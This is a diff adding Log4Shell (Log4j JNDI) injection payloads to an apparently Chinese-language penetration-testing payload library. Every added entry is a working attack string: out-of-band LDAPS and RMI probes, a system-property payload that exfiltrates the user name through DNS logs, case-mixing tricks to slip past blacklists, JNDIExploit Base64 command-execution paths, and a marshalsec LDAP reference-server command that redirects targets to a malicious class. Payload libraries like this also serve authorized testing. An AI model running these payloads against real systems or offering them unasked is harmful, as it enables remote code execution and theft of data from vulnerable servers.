@@ -135,6 +135,142 @@
       "vars": [],
       "risk": "low",
       "source": "Apache Log4j 安全公告"
+    },
+    {
+      "id": "jndi-ldaps",
+      "title": "LDAPS 加密通道探测",
+      "category": "探测与识别",
+      "code": "${jndi:ldaps://{{domain}}:636/a}",
+      "desc": "LDAPS 走加密端口，部分只封堵 389 的环境仍可出网，用于确认外联能力。",
+      "tags": [
+        "jndi",
+        "ldaps"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-rmi-local",
+      "title": "RMI 带外探测",
+      "category": "探测与识别",
+      "code": "${jndi:rmi://{{domain}}/a}",
+      "desc": "RMI 在无回显场景也可作为带外通道，先判断目标是否允许出网再指定向利用。",
+      "tags": [
+        "jndi",
+        "rmi"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-nested-hostname",
+      "title": "内置变量拼接主机名",
+      "category": "绕过技巧",
+      "code": "${jndi:ldap://${hostName}.{{domain}}/a}",
+      "desc": "拼接 hostName 等内置变量，便于在 DNS/HTTP 日志中区分不同受害主机。",
+      "tags": [
+        "jndi",
+        "nested",
+        "bypass"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-sys-prop",
+      "title": "系统属性外带",
+      "category": "绕过技巧",
+      "code": "${jndi:ldap://{{domain}}/${sys:user.name}}",
+      "desc": "在路径中引用系统属性，把用户名等信息带到 DNS/HTTP 日志，实现低噪声信息收集。",
+      "tags": [
+        "jndi",
+        "sysprop",
+        "exfil"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-upper-mix",
+      "title": "大小写混合协议名",
+      "category": "绕过技巧",
+      "code": "${jndi:lDaP://{{domain}}/a}",
+      "desc": "协议名大小写混写，部分基于字符串的黑名单只匹配全小写或全大写。",
+      "tags": [
+        "jndi",
+        "case",
+        "bypass"
+      ],
+      "vars": [
+        "domain"
+      ],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-ldap-basic-base64",
+      "title": "LDAP 路径携带 Base64 命令",
+      "category": "LDAP 利用",
+      "code": "${jndi:ldap://{{ip}}:1389/Basic/Command/Base64/{{payload_base64}}}",
+      "desc": "JNDIExploit 的 Basic/Command 路径，Base64 段放要执行的命令，需自建恶意 LDAP 服务。",
+      "tags": [
+        "jndi",
+        "ldap",
+        "exploit"
+      ],
+      "vars": [
+        "ip",
+        "payload_base64"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-rmi-basic-base64",
+      "title": "RMI 路径携带 Base64 命令",
+      "category": "RMI 利用",
+      "code": "${jndi:rmi://{{ip}}:1099/Basic/Command/Base64/{{payload_base64}}}",
+      "desc": "RMI 版本的高版本 JDK 利用路径，同样依赖自建服务端与合适的 gadget。",
+      "tags": [
+        "jndi",
+        "rmi",
+        "exploit"
+      ],
+      "vars": [
+        "ip",
+        "payload_base64"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "jndi-marshalsec",
+      "title": "marshalsec 启动 LDAP 引用服务",
+      "category": "工具与防御",
+      "code": "java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer \"http://{{ip}}:8000/#Exploit\"",
+      "desc": "marshalsec 提供 LDAP 引用服务，把目标重定向到 HTTP 上的恶意 class，仅限授权测试。",
+      "tags": [
+        "jndi",
+        "tool",
+        "ldap"
+      ],
+      "vars": [
+        "ip"
+      ],
+      "risk": "danger",
+      "source": "公开资料"
     }
   ]
 }
